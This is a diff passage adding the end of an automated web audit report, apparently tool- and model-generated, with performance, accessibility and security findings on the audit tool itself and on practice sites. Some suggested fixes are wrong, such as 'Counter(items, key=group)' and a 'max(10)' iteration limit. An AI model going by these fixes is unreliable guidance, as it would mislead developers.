+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/report.py#L172"><code>audit/report.py:172</code></a>: Using Counter inside a loop to group items by key is inefficient; it iterates over the entire collection repeatedly instead of using a single pass.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Generator passed to Counter in loop <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Move the counting logic outside the loop or use `Counter(items, key=group)`.</p>
+<p class="muted">References: RWEB 0016, RGESN 6.2</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/report.py#L235"><code>audit/report.py:235</code></a>: Creating a generator expression inside the loop and passing it to Counter is less efficient than pre-computing the counts.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Sorting inside loop iteration <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Sort the items once before iterating or use `sorted(rows.items(), key=lambda x: -x[1])`.</p>
+<p class="muted">References: RWEB 0016, RGESN 6.2</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/report.py#L238"><code>audit/report.py:238</code></a>: Calling `most_common()` on a Counter object inside the loop causes repeated sorting operations.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Min function used in loop <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Pre-compute the worst severity for each group before iterating.</p>
+<p class="muted">References: RWEB 0016, RGESN 6.2</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/report.py#L240"><code>audit/report.py:240</code></a>: Using `min` inside the loop to find the worst severity is inefficient; pre-calculate or use a single pass.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Set comprehension in loop <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Replace with `same = len(set(group)) == 1`.</p>
+<p class="muted">References: RWEB 0016, RGESN 6.2</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/report.py#L249"><code>audit/report.py:249</code></a>: Creating a set inside the loop to check uniqueness is inefficient; use `len(set(group))` or pre-computed sets.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> List comprehension splits large text <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Use an iterator or generator to process lines on demand instead of splitting the whole string.</p>
+<p class="muted">References: RWEB 0046, RGESN 6.5</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/report.py#L301"><code>audit/report.py:301</code></a>: The code splits potentially large patch content into lines, creating a list of strings that is then iterated. This loads the entire diff into memory unnecessarily.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Loop iterates over all findings <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Filter the list to only include findings with severity &#x27;critical&#x27; or &#x27;major&#x27; before iterating.</p>
+<p class="muted">References: RWEB 0021, RGESN 6.2, RGESN 7.1</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/report.py#L318"><code>audit/report.py:318</code></a>: The loop processes every finding in `tbc` without filtering for critical or major issues first. This repeats work by processing low-severity items that may not need detailed output.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Matrix generation may be expensive <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Precompute the matrix or cache it if the inputs do not change frequently.</p>
+<p class="muted">References: RWEB 0016, RGESN 6.2</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/report.py#L325"><code>audit/report.py:325</code></a>: Generating a full matrix from `meta[&#x27;coverage&#x27;]` and `kept` involves computing intersections for every axis and check. This is an invariant operation repeated for every report.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> String splitting in loop <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Parse the reason once per item or use regex to extract the category directly.</p>
+<p class="muted">References: RWEB 0016, RGESN 6.2</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/report.py#L364"><code>audit/report.py:364</code></a>: The code splits `reject_reason` strings multiple times inside a list comprehension. This is an expensive invariant operation repeated for every rejected finding.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Directory iteration without limit <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Add a limit to the iteration (e.g., `max(10)`) or use pagination logic.</p>
+<p class="muted">References: RWEB 0017</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/report.py#L416"><code>audit/report.py:416</code></a>: The code iterates over all directories in `reports_dir` without pagination or a limit, potentially loading too much data if the directory contains many reports.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Too many downloaded fonts <span class="muted">(5)</span></summary>
+<p><strong>Fix</strong>: Limit to 2 fonts (ideally system fonts), as subsetted WOFF2.</p>
+<p class="muted">References: RWEB 0032 (threshold: 2 fonts), RGESN 4.8</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L7"><code>targets/audit-00-echauffement/index.html:7</code></a>: 3 Google Fonts families: Lobster, Playfair Display, Roboto (RWEB limit: 2).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/contact.html#L7"><code>targets/audit-01-vitrine/contact.html:7</code></a>: 4 Google Fonts families: Bebas Neue, Montserrat, Open Sans, Pacifico (RWEB limit: 2).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/galerie.html#L7"><code>targets/audit-01-vitrine/galerie.html:7</code></a>: 4 Google Fonts families: Bebas Neue, Montserrat, Open Sans, Pacifico (RWEB limit: 2).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L7"><code>targets/audit-01-vitrine/index.html:7</code></a>: 4 Google Fonts families: Bebas Neue, Montserrat, Open Sans, Pacifico (RWEB limit: 2).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L7"><code>targets/audit-01-vitrine/inscription.html:7</code></a>: 4 Google Fonts families: Bebas Neue, Montserrat, Open Sans, Pacifico (RWEB limit: 2).</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Image larger than its display size <span class="muted">(5)</span></summary>
+<p><strong>Fix</strong>: Serve the image at its display size (srcset/sizes for responsive layouts).</p>
+<p class="muted">References: RWEB 0048, RGESN 6.4</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L13"><code>targets/audit-00-echauffement/index.html:13</code></a>: targets/audit-00-echauffement/img/logo.png is 600 px wide but displayed at 120 px (width set in CSS on .logo) (x5.0; x2 at most is enough for high-density screens).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/contact.html#L12"><code>targets/audit-01-vitrine/contact.html:12</code></a>: targets/audit-01-vitrine/img/logo.png is 800 px wide but displayed at 120 px (width set in CSS on .logo) (x6.7; x2 at most is enough for high-density screens).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/galerie.html#L12"><code>targets/audit-01-vitrine/galerie.html:12</code></a>: targets/audit-01-vitrine/img/logo.png is 800 px wide but displayed at 120 px (width set in CSS on .logo) (x6.7; x2 at most is enough for high-density screens).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L18"><code>targets/audit-01-vitrine/index.html:18</code></a>: targets/audit-01-vitrine/img/logo.png is 800 px wide but displayed at 120 px (width set in CSS on .logo) (x6.7; x2 at most is enough for high-density screens).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L15"><code>targets/audit-01-vitrine/inscription.html:15</code></a>: targets/audit-01-vitrine/img/logo.png is 800 px wide but displayed at 120 px (width set in CSS on .logo) (x6.7; x2 at most is enough for high-density screens).</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Image loaded without lazy loading <span class="muted">(6)</span></summary>
+<p><strong>Fix</strong>: Add loading=&quot;lazy&quot; to images and iframes below the fold.</p>
+<p class="muted">References: RWEB 0051, RGESN 6.5</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L20"><code>targets/audit-00-echauffement/index.html:20</code></a>: Below-the-fold image loaded eagerly.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/contact.html#L32"><code>targets/audit-01-vitrine/contact.html:32</code></a>: Iframe loaded eagerly.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/galerie.html#L28"><code>targets/audit-01-vitrine/galerie.html:28</code></a>: Below-the-fold image loaded eagerly.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/galerie.html#L29"><code>targets/audit-01-vitrine/galerie.html:29</code></a>: Below-the-fold image loaded eagerly.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/galerie.html#L30"><code>targets/audit-01-vitrine/galerie.html:30</code></a>: Below-the-fold image loaded eagerly.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/galerie.html#L31"><code>targets/audit-01-vitrine/galerie.html:31</code></a>: Below-the-fold image loaded eagerly.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> jQuery used for a single innerHTML call <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Replace with document.getElementById(&#x27;carrousel-contenu&#x27;) and build the img/p elements natively, then drop the jQuery dependency.</p>
+<p class="muted">References: RWEB 0015, RGESN 6.5</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/main.js#L67"><code>targets/audit-01-vitrine/js/main.js:67</code></a>: jQuery is loaded only to set the HTML of one element, adding a whole library download and parse for a trivial operation that native DOM APIs handle.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Static assets served without HTTP caching <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Set Cache-Control / maxAge on static assets.</p>
+<p class="muted">References: RWEB 0074, RGESN 6.2</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/nginx.conf#L17"><code>targets/audit-01-vitrine/nginx.conf:17</code></a>: Static files under /img/ are never cached: every visit downloads them again.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Text resources served without compression <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Turn on gzip or Brotli for HTML, CSS, JS, SVG and JSON (nginx: gzip on; gzip_types text/css application/javascript image/svg+xml application/json;).</p>
+<p class="muted">References: RWEB 0108</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/nginx.conf#L20"><code>targets/audit-01-vitrine/nginx.conf:20</code></a>: gzip off: HTML, CSS and JS travel uncompressed.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Heavy dependency for little use <span class="muted">(4)</span></summary>
+<p><strong>Fix</strong>: Use a lighter alternative or native APIs, or import only the functions you use.</p>
+<p class="muted">References: RWEB 0015, RGESN 6.5</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/package.json#L9"><code>targets/audit-01-vitrine/package.json:9</code></a>: bootstrap: lighter option: import only the CSS/JS modules in use.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/package.json#L10"><code>targets/audit-01-vitrine/package.json:10</code></a>: jquery: lighter option: native DOM APIs (querySelector, fetch, classList).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/package.json#L11"><code>targets/audit-01-vitrine/package.json:11</code></a>: lodash: lighter option: native ES2020 functions or per-function imports (lodash-es, lodash/xxx).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/package.json#L12"><code>targets/audit-01-vitrine/package.json:12</code></a>: moment: lighter option: dayjs (2 KB) or native Intl.DateTimeFormat.</li>
+</ul></details>
+<h2 id="confirm">To be confirmed by a person</h2><ul>
+<li><span class="sev major">major</span> Accessibility, <a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L2"><code>targets/audit-01-vitrine/inscription.html:2</code></a>: Page language declared as English, content French. The page is written in French but declares lang=&quot;en&quot;. Screen readers will read the French text with English pronunciation rules, which makes it very hard to understand. To confirm: The code audit finding states that the page content is Fren</li>
+<li><span class="sev major">major</span> Accessibility, <a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L62"><code>targets/audit-01-vitrine/inscription.html:62</code></a>: Form result message not announced. This empty paragraph is probably filled in by js/inscription.js with the success or error message after submission. It has no live region, so screen readers won&#x27;t announce the message when it appears. To confirm: The finding assumes the paragrap</li>
+<li><span class="sev major">major</span> Security, <a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/admin.html#L22"><code>targets/audit-01-vitrine/admin.html:22</code></a>: Sensitive export URLs exposed behind client-side hiding. Direct links to the members export (line 21) and the medical certificates archive (line 22) are written into a public static page. The only thing hiding them is the HTML `hidden` attribute on the dashboard section, which is revealed by a client-side </li>
+<li><span class="sev major">major</span> Green IT, <a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L9"><code>targets/audit-00-echauffement/index.html:9</code></a>: Whole unminified jQuery loaded, blocking render. The page loads all of jQuery 3.7.1, and the unminified build at that (about 280 KB raw, about 85 KB gzipped). It also sits in &lt;head&gt; with no defer, so it blocks the first render. The code shown only uses it for small DOM tasks like removing an </li>
+<li><span class="sev major">major</span> Green IT, <a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L13"><code>targets/audit-01-vitrine/index.html:13</code></a>: Whole unminified Lodash loaded in head. This loads the full, unminified Lodash file (about 540 KB raw) in &lt;head&gt; without defer, which blocks rendering. A showcase page like this one most likely uses only a few helpers. To confirm: The provided code context is limited to the HTML `&lt</li>
+<li><span class="sev major">major</span> Green IT, <a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L14"><code>targets/audit-01-vitrine/index.html:14</code></a>: Full Moment.js with all locales loaded. This loads the unminified Moment.js build that includes every locale (several hundred KB), just to format a few dates. The script sits in &lt;head&gt; without defer, so it blocks the first render. Moment.js is also no longer maintained. To confirm: T</li>
+<li><span class="sev major">major</span> Green IT, <a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/main.js#L3"><code>targets/audit-01-vitrine/js/main.js:3</code></a>: Moment.js loaded for one date format. Moment.js plus its French locale is a heavy, deprecated library loaded only to format a date (line 56), while a native formatter (formaterDate) already exists in the file. To confirm: The provided code snippet is too limited to verify the finding. It</li>
+<li><span class="sev minor">minor</span> Accessibility, <a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L33"><code>targets/audit-00-echauffement/index.html:33</code></a>: Loading status not announced to screen readers. The opening-hours status first says &quot;Chargement…&quot; (Loading). The script then appears to replace it with the open/closed status. The paragraph has no aria-live or role=&quot;status&quot;, so screen readers may not announce the new text when </li>
+<li><span class="sev minor">minor</span> Green IT, <a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/ancien-carrousel.js#L9"><code>targets/audit-01-vitrine/js/ancien-carrousel.js:9</code></a>: All carousel images preloaded upfront. Every image in the list starts downloading as soon as the carousel starts, even though only one is shown at a time. Images the user may never see still get downloaded. To confirm: Context is missing regarding how the `precharger` function is called a</li>
+<li><span class="sev minor">minor</span> Green IT, <a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/ancien-carrousel.js#L27"><code>targets/audit-01-vitrine/js/ancien-carrousel.js:27</code></a>: Carousel timer runs even when not visible. The setInterval keeps changing slides every 4 seconds for as long as the page is open. It does not stop when the tab is hidden or the carousel is scrolled off screen, so it keeps doing DOM updates and repaints that nobody sees. To confirm: Context is</li>
+</ul>
+<h2 id="coverage">Coverage</h2><table><caption>What each family of checks covered</caption><thead><tr><th scope="col">Axis</th><th scope="col">Check</th><th scope="col">Status</th><th scope="col">Findings</th><th scope="col">How or why</th></tr></thead><tbody>
+<tr><td>Accessibility</td><th scope="row">Text alternatives of images (RGAA 1)</th><td>done</td><td class="n">5</td><td>rules, html-validate, model</td></tr>
+<tr><td>Accessibility</td><th scope="row">Colours and contrast (RGAA 3)</th><td>done</td><td class="n">5</td><td>rules, model</td></tr>
+<tr><td>Accessibility</td><th scope="row">Tables (RGAA 5)</th><td>done</td><td class="n">1</td><td>rules, model</td></tr>
+<tr><td>Accessibility</td><th scope="row">Links, buttons and keyboard (RGAA 6, 7, 12)</th><td>done</td><td class="n">12</td><td>rules, html-validate, model</td></tr>
+<tr><td>Accessibility</td><th scope="row">Language, title, headings (RGAA 8, 9)</th><td>done</td><td class="n">6</td><td>rules, html-validate, model</td></tr>
+<tr><td>Accessibility</td><th scope="row">Frames (RGAA 2)</th><td>done</td><td class="n">1</td><td>rules, model</td></tr>
+<tr><td>Accessibility</td><th scope="row">Forms (RGAA 11)</th><td>done</td><td class="n">10</td><td>rules, html-validate, model</td></tr>
+<tr><td>Accessibility</td><th scope="row">Dynamic content, ARIA, status messages (RGAA 7)</th><td>done</td><td class="n">1</td><td>model</td></tr>
+<tr><td>Security</td><th scope="row">Secrets in the code and the git history</th><td>done</td><td class="n">10</td><td>rules, gitleaks, model</td></tr>
+<tr><td>Security</td><th scope="row">Injection (SQL, NoSQL, command, eval, path, SSRF, XXE)</th><td>done</td><td class="n">5</td><td>rules, semgrep, model</td></tr>
+<tr><td>Security</td><th scope="row">Cross-site scripting (XSS)</th><td>done</td><td class="n">8</td><td>rules, semgrep, model</td></tr>
+<tr><td>Security</td><th scope="row">Access control and authentication</th><td>done</td><td class="n"></td><td>model</td></tr>
+<tr><td>Security</td><th scope="row">Vulnerable or unpinned dependencies</th><td>done</td><td class="n">12</td><td>rules, osv-scanner, model</td></tr>
+<tr><td>Security</td><th scope="row">Third-party scripts without integrity (SRI)</th><td>done</td><td class="n">10</td><td>rules, model</td></tr>
+<tr><td>Security</td><th scope="row">Server and HTTP settings (TLS, headers, listing, CORS, cookies)</th><td>done</td><td class="n">13</td><td>rules, model</td></tr>
+<tr><td>Security</td><th scope="row">Containers and CI (Dockerfile, GitHub Actions)</th><td>done</td><td class="n">6</td><td>rules, model</td></tr>
+<tr><td>Security</td><th scope="row">Hidden instructions aimed at AI tools</th><td>done</td><td class="n">3</td><td>rules, model</td></tr>
+<tr><td>Green IT</td><th scope="row">Images: weight, format, size</th><td>done</td><td class="n">12</td><td>rules, model</td></tr>
+<tr><td>Green IT</td><th scope="row">Lazy loading and autoplay</th><td>done</td><td class="n">7</td><td>rules, model</td></tr>
+<tr><td>Green IT</td><th scope="row">Network: polling, requests in loops, SELECT *</th><td>done</td><td class="n">4</td><td>rules, eslint, model</td></tr>
+<tr><td>Green IT</td><th scope="row">Compression and browser caching</th><td>done</td><td class="n">2</td><td>rules, model</td></tr>
+<tr><td>Green IT</td><th scope="row">Dependency and font weight</th><td>done</td><td class="n">11</td><td>rules, model</td></tr>
+<tr><td>Green IT</td><th scope="row">Page weight (EcoIndex)</th><td>done</td><td class="n"></td><td>rules, model</td></tr>
+</tbody></table>
+<p class="muted">Footprint of this audit: 29.08 Wh, 2.46 g CO2e, 145 model call(s).</p>
+</main></body></html>
